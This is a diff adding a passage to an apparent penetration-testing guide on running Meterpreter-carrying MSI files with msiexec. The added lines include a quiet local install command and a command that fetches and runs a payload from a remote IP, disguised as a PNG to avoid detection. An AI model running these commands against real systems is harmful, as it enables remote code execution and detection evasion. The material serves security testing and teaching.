@@ -12,3 +12,15 @@ Metasploit MSFVenom can be used to generate MSI files that contain a Meterpreter
 Execution of the MSI file on the target system will return a Meterpreter session:
 
 ![MSIEXEC - Meterpreter](https://pentestlab.files.wordpress.com/2017/06/msiexec-meterpreter.png)
+
+Msiexec utility has the ability to execute MSI files either locally or remotely. Additionally MSI files that have been renamed to PNG to avoid detection can be also executed normally and have the same results.
+
+`msiexec /quiet /i cmd.msi`
+
+`msiexec /q /i http://192.168.100.3/tmp/cmd.png`
+
+![](https://pentestlab.files.wordpress.com/2017/06/msiexec-command-prompt.png)
+
+If command prompt is locked then MSIEXEC can be executed from Windows Run:
+
+![](https://pentestlab.files.wordpress.com/2017/06/msiexec-via-run.png)
